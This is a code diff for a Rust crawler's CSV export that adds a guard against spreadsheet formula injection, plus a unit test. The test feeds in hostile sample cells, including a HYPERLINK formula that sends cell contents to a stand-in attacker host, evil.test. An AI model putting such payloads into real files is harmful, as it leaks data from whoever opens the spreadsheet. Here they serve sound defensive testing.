@@ -10,8 +10,15 @@ use crate::issues::Issue;
 use crate::overview::FilterCounts;
 use crate::session::CrawlData;
 
+/// A cell of a CSV line. Crawled text that a spreadsheet would run as a formula gets a `'` before it.
 pub(crate) fn field(s: &str) -> String {
-    if s.contains([',', '"', '\n', '\r']) { format!("\"{}\"", s.replace('"', "\"\"")) } else { s.to_string() }
+    let mark = if is_formula(s) { "'" } else { "" };
+    if s.contains([',', '"', '\n', '\r']) { format!("\"{mark}{}\"", s.replace('"', "\"\"")) } else { format!("{mark}{s}") }
+}
+
+/// Whether a spreadsheet would take `s` for a formula. A number with a sign isn't one.
+fn is_formula(s: &str) -> bool {
+    s.starts_with(['=', '+', '-', '@', '\t', '\r']) && s.len() > 1 && s.parse::<f64>().is_err()
 }
 
 /// `tab`'s column headers, as the table shows them.
@@ -128,4 +135,21 @@ pub fn overview_csv(counts: &FilterCounts, a: &Analysis, th: &Thresholds, path: 
     }
     f.flush()?;
     Ok(5 + lines.len())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn a_crawled_text_is_never_a_formula() {
+        assert_eq!(field("=1+1"), "'=1+1");
+        assert_eq!(field("=HYPERLINK(\"https://evil.test/?\"&A1,\"open\")"), "\"'=HYPERLINK(\"\"https://evil.test/?\"\"&A1,\"\"open\"\")\"");
+        for s in ["@SUM(A1)", "+1+1", "-1+1", "\t=1", "\r=1"] {
+            assert!(field(s).trim_start_matches('"').starts_with('\''), "{s:?}");
+        }
+        for s in ["-5", "+0.25", "-", "https://a.test/?a=1", "a=b", ""] {
+            assert_eq!(field(s), s);
+        }
+    }
 }
